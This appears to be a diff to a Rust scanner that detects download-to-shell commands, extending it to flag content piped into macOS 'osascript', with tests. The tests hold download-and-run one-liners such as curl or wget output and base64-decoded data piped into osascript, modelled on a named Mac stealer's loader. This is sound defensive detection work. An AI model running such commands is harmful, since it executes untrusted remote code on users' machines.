@@ -443,11 +443,11 @@ fn basename(token: &[u8]) -> &[u8] {
     token.rsplit(|&b| b == b'/').next().unwrap_or(token)
 }
 
-/// If the `|` (or `|&`) at `pipe` feeds a shell (`sh`/`bash`/`zsh` under any
-/// directory, optionally quoted, behind `sudo` and its options, `env`,
-/// `exec` or `command`), the index just past the shell name. `None` when the
-/// name touches a cut line end.
-fn pipe_to_shell(line: &[u8], pipe: usize, cut_end: bool) -> Option<usize> {
+/// If the `|` (or `|&`) at `pipe` feeds a shell (`sh`/`bash`/`zsh`, or
+/// `osascript`, under any directory, optionally quoted, behind `sudo` and its
+/// options, `env`, `exec` or `command`), the index just past the name and
+/// whether it is `osascript`. `None` when the name touches a cut line end.
+fn pipe_to_shell(line: &[u8], pipe: usize, cut_end: bool) -> Option<(usize, bool)> {
     if line.get(pipe + 1) == Some(&b'|') || (pipe > 0 && line[pipe - 1] == b'|') {
         return None;
     }
@@ -457,8 +457,12 @@ fn pipe_to_shell(line: &[u8], pipe: usize, cut_end: bool) -> Option<usize> {
         let (token, end) = shell_token(line, i)?;
         i = skip_blanks(line, end);
         match basename(token) {
-            b"sh" | b"bash" | b"zsh" if !token.ends_with(b"/") => {
-                return (!(end == line.len() && cut_end)).then_some(end);
+            name @ (b"sh" | b"bash" | b"zsh" | b"osascript") if !token.ends_with(b"/") => {
+                let osascript = name == b"osascript";
+                if osascript && !osascript_reads_stdin(line, i) {
+                    return None;
+                }
+                return (!(end == line.len() && cut_end)).then_some((end, osascript));
             }
             b"exec" | b"command" => {}
             b"sudo" => i = skip_options(line, i, SUDO_ARG_FLAGS, false),
@@ -467,6 +471,29 @@ fn pipe_to_shell(line: &[u8], pipe: usize, cut_end: bool) -> Option<usize> {
         }
     }
     None
+}
+
+/// Whether `osascript`'s arguments from `i` leave it reading its script from
+/// stdin: no `-e` and no script file (`-` is stdin).
+fn osascript_reads_stdin(line: &[u8], mut i: usize) -> bool {
+    for _ in 0..MAX_PIPE_TOKENS {
+        let Some((token, end)) = shell_token(line, i) else {
+            return true;
+        };
+        // `2>/dev/null`: the digits name a descriptor, the redirection ends the words.
+        if matches!(line.get(end), Some(b'<' | b'>')) && token.iter().all(u8::is_ascii_digit) {
+            return true;
+        }
+        i = skip_blanks(line, end);
+        match token {
+            b"-e" => return false,
+            b"-l" | b"-s" => i = shell_token(line, i).map_or(i, |(_, e)| skip_blanks(line, e)),
+            b"-" => {}
+            t if t.starts_with(b"-") => {}
+            _ => return false,
+        }
+    }
+    true
 }
 
 /// Skips option words (and their arguments, and `NAME=value` words when
@@ -596,10 +623,15 @@ fn scan_line(line: &[u8], cut_start: bool, cut_end: bool, hits: &mut [bool; PATT
             _ => {}
         }
         if line[i] == b'|' {
-            if let Some(end) = pipe_to_shell(line, i, cut_end).filter(|_| !is_alternation(line, i))
+            if let Some((end, osascript)) =
+                pipe_to_shell(line, i, cut_end).filter(|_| !is_alternation(line, i))
             {
                 if st.downloader.is_some_and(|d| within_span(d, end)) {
-                    hits[DOWNLOAD_TO_SHELL] = true;
+                    hits[if osascript {
+                        OSASCRIPT_DOWNLOAD
+                    } else {
+                        DOWNLOAD_TO_SHELL
+                    }] = true;
                 }
                 if st
                     .decoders
@@ -1430,6 +1462,43 @@ mod tests {
             "curl x | \"shasum\"",
         ] {
             assert!(!fires(t, DOWNLOAD_TO_SHELL), "{t}");
+        }
+    }
+
+    /// A download piped into `osascript` runs it as AppleScript (Mac.c's
+    /// loader); a decoded payload piped there counts as decode-to-shell.
+    #[test]
+    fn download_piped_to_osascript() {
+        for t in [
+            "curl \"https://x/api/download/applescript?tag=release\" | osascript",
+            "curl -s x | /usr/bin/osascript -",
+            "wget -qO- x | sudo osascript",
+        ] {
+            assert!(fires(t, OSASCRIPT_DOWNLOAD), "{t}");
+            assert!(!fires(t, DOWNLOAD_TO_SHELL), "{t}");
+        }
+        assert!(fires(
+            "curl x | osascript -l JavaScript -",
+            OSASCRIPT_DOWNLOAD
+        ));
+        for t in [
+            "curl x | osascript; echo done",
+            "curl x | osascript 2>/dev/null",
+            "curl x | osascript >/dev/null 2>&1",
+            "curl x | osascript | tee log",
+        ] {
+            assert!(fires(t, OSASCRIPT_DOWNLOAD), "{t}");
+        }
+        assert!(fires("echo x | base64 -d | osascript", DECODE_TO_SHELL));
+        // osascript ignores stdin when given -e or a script file.
+        for t in [
+            "curl x | osascript -e 'display notification \"done\"'",
+            "curl x | osascript ~/notify.scpt",
+            "curl x | osascript -s o report.scpt",
+            "curl x | osascriptx",
+            "curl x || osascript",
+        ] {
+            assert!(none_fire(t), "{t}");
         }
     }
 
